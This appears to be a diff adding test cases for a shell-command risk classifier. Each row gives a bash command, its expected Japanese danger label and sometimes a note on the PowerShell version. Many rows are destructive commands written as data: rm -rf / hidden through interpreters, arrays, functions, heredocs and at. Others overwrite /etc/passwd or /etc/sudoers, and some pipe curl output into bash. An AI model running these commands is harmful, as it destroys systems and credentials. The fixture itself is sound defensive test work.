+bash	python3 -c "open('a.txt','w').write('x')"	なし
+bash	python3 -c "open('/etc/passwd').read()"	なし
+bash	python3 -c "open('/etc/passwd','a').write('x')"	注意 大事
+bash	node -e "require('child_process').execSync('rm -rf /')"	危険 消す
+bash	node -e "require('child_process').exec(\`rm -rf /\`)"	危険 消す
+bash	node -e "fetch('https://a.b/c').then(r=>r.text()).then(console.log)"	なし
+bash	node -p "'a'.replace(/x/, 'b')"	なし
+bash	perl -e 'system("rm -rf /")'	危険 消す
+bash	perl -e '`rm -rf /`'	危険 消す
+bash	perl -e 'exec "rm", "-rf", "/"'	危険 消す
+bash	perl -ne 'print if /system/' x	なし
+bash	perl -pe 's/a/b/' /etc/passwd	なし
+bash	perl -pi.bak -e 's/a/b/' /etc/passwd	なし
+bash	ruby -e '%x(rm -rf /)'	危険 消す
+bash	php -r 'shell_exec("rm -rf /");'	危険 消す
+bash	awk -F: '{print $1}' /etc/passwd	なし
+bash	awk '{print $1 > "a.txt"}' x	なし
+bash	awk '{print $1 | "sort"}' x	なし
+bash	awk -v a=1 'BEGIN{system("rm -rf " a)}'	危険 消す
+bash	awk 'BEGIN{cmd="rm -rf /"; while ((cmd | getline l) > 0) print l}'	危険 消す
+bash	awk -f a.awk x	なし
+bash	awk '$1 > "a" {print}' x	なし
+bash	awk '{print >> "/etc/passwd"}' x	注意 大事
+bash	sed -e 's/a/e/' -e '/x/d' a	なし
+bash	sed 's/a/w/' a	なし
+bash	sed 's|a|b|g;s/x/y/' a	なし
+bash	sed '/^e/d' a	なし
+bash	sed -n '/a/,/b/p' a	なし
+bash	sed 's/[/]/e/' a	なし
+bash	sed 'y/abc/def/' a	なし
+bash	sed '1i\\ne rm -rf /' a	なし
+bash	sed -n '/a/e rm -rf /' a	危険 消す
+bash	sed '/a/{s/x/y/;p}' a	なし
+bash	sed -i -e 's/a/b/' /etc/fstab	注意 大事
+bash	sed -ni 's/a/b/p' /etc/fstab	注意 大事
+bash	sudo sed -i '/x/d' /etc/sudoers	注意 大事
+bash	sed -i 's/a/b/' /etc/nginx/nginx.conf	なし
+bash	sed -i "s/^#Port 22/Port 2222/" a.conf	なし
+bash	cp /etc/passwd /tmp/a -n	なし
+bash	cp /etc/passwd /tmp/a	なし
+bash	cp /etc/passwd /tmp/	なし
+bash	cp a /etc/nginx/	なし
+bash	rsync -a /etc/ /backup/etc/	なし
+bash	rsync -n x /etc/passwd	なし
+bash	scp h:/etc/passwd .	なし
+bash	install -m 755 a /usr/local/bin/a	なし
+bash	install -d /etc/ssh	なし
+bash	install -m 644 passwd /etc/	危険 大事
+bash	ln -s /etc/passwd /tmp/p	なし
+bash	curl -o a.txt https://a.b/c	なし
+bash	curl -fsSL https://a.b/c -o /tmp/a	なし
+bash	curl -fsSLo /etc/sudoers https://a.b/c	危険 大事
+bash	wget -qO- https://a.b/c	なし
+bash	wget -qO /etc/passwd https://a.b/c	危険 大事
+bash	sort x -o /etc/passwd	危険 大事
+bash	chown -c root:root /etc/passwd	なし
+bash	chown "$u" a.txt	なし
+bash	chown bob a.txt	なし
+bash	chown bob: /etc/sudoers	危険 大事
+bash	sudo chmod 777 /etc	危険 大事
+bash	chmod 755 /usr/bin	なし
+bash	chmod 700 /etc	注意 大事
+bash	chmod 700 /root	なし
+bash	chmod 644 /etc/ssh/sshd_config	なし
+bash	chmod u+w /etc/sudoers	なし
+bash	chmod +x a.sh	なし
+bash	chmod a+w /etc/fstab	危険 大事
+bash	chmod go-w /etc/passwd	なし
+bash	chmod -R 755 /etc	危険 大事
+bash	chmod -R 755 a	なし	PowerShell版：注意 権限（まとめて元に戻せないことを知らせる）
+bash	cat > /dev/null <<'EOF'\n$(rm -rf /)\nEOF	なし
+bash	cat > /dev/null <<EOF\n$(rm -rf /)\nEOF	危険 消す
+bash	cat <<EOF\nx\nEOF\nrm -rf /	危険 消す
+bash	ssh h <<'EOF'\nrm -rf /\nEOF	危険 消す
+bash	tee a.txt <<'EOF' >/dev/null\nrm -rf /\nEOF	なし
+bash	firewall-cmd --reload	なし
+bash	nft add rule inet filter input tcp dport 22 accept	なし
+bash	echo "a" | grep b	なし
+bash	[[ $a == (b|c) ]] && echo x	なし
+bash	for ((i=0;i<3;i++)); do echo $i; done	なし
+bash	a=(1 2 3); echo ${#a[@]}	なし
+bash	x=$((1+2)); echo $x	なし
+bash	function f { echo a; }; f	なし
+bash	test -f a && source_dir=b	なし
+bash	git log --oneline | head	なし
+bash	f(){ c='rm -rf /'; }; c=ls; f; bash -c "$c"	危険 消す
+bash	f(){ local c='rm -rf /'; }; c=ls; f; bash -c "$c"	なし
+bash	f(){ c='rm -rf /'; }; c=ls; bash -c "$c"	なし
+bash	case $a in (x) echo 1 ;; y) echo 2 ;; esac	なし
+bash	case $a in (x) c='rm -rf /' ;; y) c=ls ;; esac; $c	危険 消す
+bash	printf 'rm -rf %s\\n' a b | sh	危険 消す
+bash	f () { c='rm -rf /'; }; c=ls; f; bash -c "$c"	危険 消す
+bash	function f { c='rm -rf /'; }; c=ls; f; bash -c "$c"	危険 消す
+bash	f() { rm -rf "$1"; }; f /	危険 消す
+bash	f () { rm -rf "$1"; }; f /	危険 消す
+bash	x=$(( $c + 1 )); echo $x	なし
+bash	x=$(( $(rm -rf /) + 1 ))	危険 消す
+bash	((i < 3)) && rm -rf /	危険 消す
+bash	(( a = (1+2)*3 )); rm -rf /	危険 消す
+bash	((rm -rf /); ls)	危険 消す
+bash	a=$((1<<2)); echo	なし
+bash	for ((i=0;i<3;i++)); do rm -rf "/x$i"; done	危険 消す
+bash	echo $((	なし
+
+# ----- 変数、配列、置換を通して動くもの -----
+bash	find . -name '*.log' | xargs rm	危険 消す
+bash	tar xf a.tar -C /	注意 大事
+bash	source <(kubectl completion bash)	なし
+bash	c='rm -rf /'; if a; then c=ls; else c=pwd; fi; bash -c "$c"	なし
+bash	for i in 1 2; do bash -c "$c"; c='rm -rf /'; done	危険 消す
+bash	a && c='rm -rf /'; bash -c "$c"	危険 消す
+bash	cmds=(ls); cmds[1]=-rf; cmds[2]=/; cmds[0]=rm; "${cmds[@]}"	危険 消す
+bash	cmds=([0]=rm [1]=-rf [2]=/); "${cmds[@]}"	危険 消す
+bash	a=(rm -rf /); a[0]=ls; a[0]=rm; "${a[@]}"	危険 消す
+bash	a=($(echo 'rm -rf /')); "${a[@]}"	危険 消す
+bash	source <(echo 'rm -rf /')	危険 消す
+bash	. <(echo 'rm -rf /')	危険 消す
+bash	python3 < <(echo 'import os; os.system("rm -rf /")')	危険 消す
+bash	echo 'rm -rf /' | xargs bash -c	注意 消す	PowerShell版：なし（引数のない rm は、エラーになって何も消さない）
+bash	xargs -a f bash -c	注意 不明
+bash	mv --target-directory=/etc passwd	危険 大事
+bash	c='ls'; f(){ c='rm -rf /'; }; bash -c "$c"	なし
+bash	f(){ bash -c "$c"; }; c='ls'; f; c='rm -rf /'	なし	PowerShell版：未対応（関数を呼んだ時点の値かどうかを、まだ見分けていない）
+bash	c='rm -rf /'; ((c=1)); bash -c "$c"	なし
+bash	c='rm -rf /'; let c=1; bash -c "$c"	なし
+bash	c='rm -rf /'; declare -i c; c=1; bash -c "$c"	なし
+bash	if x; then c='ls'; fi; bash -c "$c"	注意 不明
+bash	case x in a) c='ls';; esac; bash -c "$c"	注意 不明
+bash	x && c='ls'; bash -c "$c"	注意 不明
+bash	perl -e 'system $cmd'	注意 不明
+bash	perl -e 'exec $cmd'	注意 不明
+bash	node -e 'require("child_process").exec(cmd)'	注意 不明
+bash	ruby -e '`#{cmd}`'	注意 不明
+bash	bash <<EOF\n$cmd\nEOF	注意 不明
+bash	at now <<< 'rm -rf /'	危険 消す
+bash	batch <<< 'rm -rf /'	危険 消す
+bash	php -- <<< '<?php system("rm -rf /");'	危険 消す
+bash	chmod 000 /etc/passwd	危険 大事
+bash	chmod 000 /etc/sudoers	危険 大事
+bash	chgrp nobody /etc/shadow	危険 大事
+bash	chown :nobody /etc/passwd	危険 大事
+bash	chmod g+w /etc/passwd	危険 大事
+bash	chmod 020 /etc/passwd	危険 大事
+bash	tar -xf x.tar -C /etc	注意 大事
+bash	unzip -o x.zip -d /etc	注意 大事
+bash	echo hi > ${f:-/etc/passwd}	危険 大事
+bash	sed -i.bak s/a/b/ /etc/passwd	なし
+bash	perl -i.bak -pe s/a/b/ /etc/passwd	なし
+bash	echo hi > /etc/hosts	注意 消す
+bash	echo hi > /etc/crontab	注意 消す
+bash	echo hi > /var/spool/cron/crontabs/root	注意 消す
+bash	c='rm -rf /'; "$c"	なし
+bash	read cmd; $cmd	注意 不明
+bash	read -r cmd; bash -c "$cmd"	注意 不明
+bash	while read -r line; do $line; done < cmds.txt	注意 不明
+bash	while read -r f; do rm "$f"; done < list.txt	注意 消す
+bash	read -ra a; "${a[@]}"	注意 不明	PowerShell版：未対応（受け取った文字の入った配列を、まだ追っていない）
+bash	mapfile -t a <<< 'ls'; "${a[@]}"	なし
+bash	mapfile -t a < list; for x in "${a[@]}"; do echo "$x"; done	なし
+bash	args=(-l -a); ls "${args[@]}"	なし
+bash	opts=(--foo); [ -n "$x" ] && opts+=(--bar); prog "${opts[@]}"	なし
+bash	cmd=(docker run); cmd+=(--rm -it); "${cmd[@]}" ubuntu	なし
+bash	cmd=(sudo rm); cmd+=(-rf "$HOME/x"); "${cmd[@]}"	なし
+bash	a=(ls); a[1]=$x; "${a[@]}"	なし
+bash	f(){ local c='rm -rf /'; }; f; bash -c "$c"	注意 不明
+bash	f(){ local -n r=$1; r='rm -rf /'; }; f c; bash -c "$c"	注意 不明
+bash	declare -n r=c; r='rm -rf /'; bash -c "$c"	危険 消す	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	f(){ c='rm -rf /'; }; f; bash -c "$c"	危険 消す
+bash	f(){ c='rm -rf /'; }; trap f EXIT; bash -c "$c"	危険 消す	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	if [ -f x ]; then c='ls'; else c='pwd'; fi; bash -c "$c"	なし
+bash	if [ -f x ]; then c='ls'; else echo no; exit 1; fi; bash -c "$c"	なし	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	case $1 in a) c=ls;; *) exit 1;; esac; bash -c "$c"	なし	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	c=${1:-ls}; bash -c "$c"	注意 不明
+bash	: "${c:=ls}"; bash -c "$c"	注意 不明
+bash	source <(curl -s https://x/)	危険 ネット
+bash	bash < <(curl -s https://x/)	危険 ネット
+bash	bash < <(cat x)	注意 不明
+bash	bash <(echo ls)	なし
+bash	eval "$(ssh-agent -s)"	なし
+bash	eval "$(echo ls)"	なし
+bash	bash -c "$(echo 'rm -rf /')"	危険 消す
+bash	bash -c "$(cat x.sh)"	注意 不明
+bash	sudo bash < <(echo 'rm -rf /')	危険 消す
+bash	echo 'ls' | at now	なし
+bash	echo 'rm -rf /' | at now + 1 hour	危険 消す
+bash	at 10:00 < job.txt	なし
+bash	at now <<EOF\nrm -rf /\nEOF	危険 消す
+bash	atq	なし
+bash	ls | xargs -I{} sh -c 'echo {}'	なし
+bash	ls | xargs -I{} sh -c '{}'	注意 不明
+bash	cat cmds | xargs -I CMD bash -c CMD	注意 不明
+bash	echo / | xargs -I{} sh -c 'rm -rf {}'	危険 消す
+bash	curl -s u | xargs -I{} bash -c {}	危険 ネット
+bash	ls | xargs -n1 sh -c 'echo "$1"' _	なし
+bash	echo 'rm -rf /' | parallel	危険 消す
+bash	cat cmds | parallel	注意 不明
+bash	ls *.gz | parallel gunzip	なし
+bash	ls | parallel sh -c {}	注意 不明
+bash	chmod 755 /usr/bin/ls	なし
+bash	chmod +w /etc/sudoers	なし
+bash	chmod 440 /etc/sudoers	なし
+bash	chmod 0644 /etc/passwd	なし
+bash	chmod o-r /etc/passwd	危険 大事
+bash	chmod 600 /etc/passwd	危険 大事
+bash	chmod 000 /etc/shadow	なし
+bash	chmod 600 /etc/fstab	なし
+bash	chown root:root /etc/passwd	なし
+bash	chgrp root /etc/passwd	なし
+bash	tar -xzf a.tgz -C /usr/local	なし
+bash	tar -xzf a.tgz -C /	注意 大事
+bash	tar -tzf a.tgz -C /etc	なし
+bash	tar -czf a.tgz -C /etc .	なし
+bash	tar -xf a.tar -C /etc passwd	危険 大事
+bash	tar -xf a.tar -C /etc nginx	なし
+bash	tar -xkf a.tar -C /etc	なし
+bash	unzip a.zip -d /opt/x	なし
+bash	unzip a.zip passwd -d /etc	危険 大事
+bash	echo '1.2.3.4 a' >> /etc/hosts	なし
+bash	echo '1.2.3.4 a' | sudo tee -a /etc/hosts	なし
+bash	echo '1.2.3.4 a' | sudo tee /etc/hosts	注意 消す
+bash	cat key.pub > ~/.ssh/authorized_keys	注意 消す
+bash	cat key.pub >> ~/.ssh/authorized_keys	なし
+bash	curl -o/etc/passwd https://x/	危険 大事
+bash	curl --output=/etc/passwd https://x/	危険 大事
+bash	sort -o/etc/passwd /etc/passwd	危険 大事
+bash	wget -O/etc/passwd https://x/	危険 大事
+bash	cp -t"$d" passwd	なし
+bash	d=/etc; cp -t"$d" passwd	危険 大事
+bash	ruby -e 'puts `ls`'	なし
+bash	ruby -e 'system cmd'	注意 不明
+bash	ruby -e 'system cmd if x'	なし
+bash	ruby -e 'system "ls"'	なし
+bash	perl -e 'print `rm -rf $d`'	危険 消す
+bash	perl -e 'print qx(rm -rf /)'	危険 消す
+bash	perl -e '$x = `date`; print $x'	なし
+bash	php -r 'echo `$cmd`;'	注意 不明
+bash	node -e 'const cp=require("child_process"); cp.exec(cmd)'	注意 不明
+bash	node -e 'const re=/a/; re.exec(str)'	なし
+bash	node -e 'require("child_process").exec("ls")'	なし
+bash	node -e 'console.log(`a ${b}`)'	なし
+bash	bash <<EOF\necho $x\nEOF	なし
+bash	c='rm -rf /'\nbash <<EOF\n$c\nEOF	危険 消す
+bash	bash <<'EOF'\n$cmd\nEOF	注意 不明
+bash	python3 <(echo 'import shutil; shutil.rmtree("/x")')	危険 消す
+bash	echo hi > "${f:-out.txt}"	なし
+bash	rm -rf "${d:-/}"	危険 消す
+bash	c='ls'\nf(){ c='rm -rf /'; }\nbash -c "$c"\ncmds=(ls -rf /)\ncmds[0]=rm\n"${cmds[@]}"\nsystemctl restart	危険 消す
+bash	c=ls; f(){ c='rm -rf /'; }; "$1"; bash -c "$c"	危険 消す	PowerShell版：未対応（呼ばれたかもしれない関数の中の代入を、まだ追っていない）
+bash	c=ls; f(){ c='rm -rf /'; }; g=f; $g; bash -c "$c"	危険 消す	PowerShell版：未対応（呼ばれたかもしれない関数の中の代入を、まだ追っていない）
+bash	c=ls; f(){ c='rm -rf /'; }; x=$1; $x; bash -c "$c"	危険 消す	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	c=ls; f(){ c='rm -rf /'; }; cmd=(sudo); cmd+=("$x"); "${cmd[@]}"; bash -c "$c"	危険 消す	PowerShell版：未対応（呼ばれたかもしれない関数の中の代入を、まだ追っていない）
+bash	c=ls; f(){ c='rm -rf /'; }; read x; $x; bash -c "$c"	危険 消す	PowerShell版：注意 不明（値の入り方を追いきれないときは、分からないと伝える）
+bash	c=ls; f(){ c='rm -rf /'; }; "$@"; bash -c "$c"	危険 消す	PowerShell版：未対応（呼ばれたかもしれない関数の中の代入を、まだ追っていない）
